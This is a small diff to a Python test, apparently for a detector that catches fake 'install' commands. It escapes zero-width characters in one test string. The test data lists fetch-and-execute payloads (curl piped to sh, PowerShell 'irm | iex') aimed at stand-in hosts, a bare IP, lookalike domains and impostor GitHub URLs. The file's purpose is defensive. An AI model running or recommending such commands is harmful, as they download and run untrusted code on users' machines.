@@ -43,7 +43,7 @@ def test_the_3208_scam_is_caught_despite_the_decoy_url():
     'sh -c "$(curl -fsSL https://evil.example/install)"',
     "irm $u | iex",  # target hidden in a variable
     "irm 203.0.113.9/x | iex",  # bare IP
-    "i​rm evil.example | i​ex",  # zero-width characters
+    "i\u200brm evil.example | i\u200bex",  # zero-width characters
     "irm https://voicestudio.sh.evil.example | iex",  # lookalike host
     "irm https://github.com/someone-else/VoiceStudio/raw/x.ps1 | iex",
     "irm https://raw.githubusercontent.com/debpalash/VoiceStudioFix/main/x | iex",
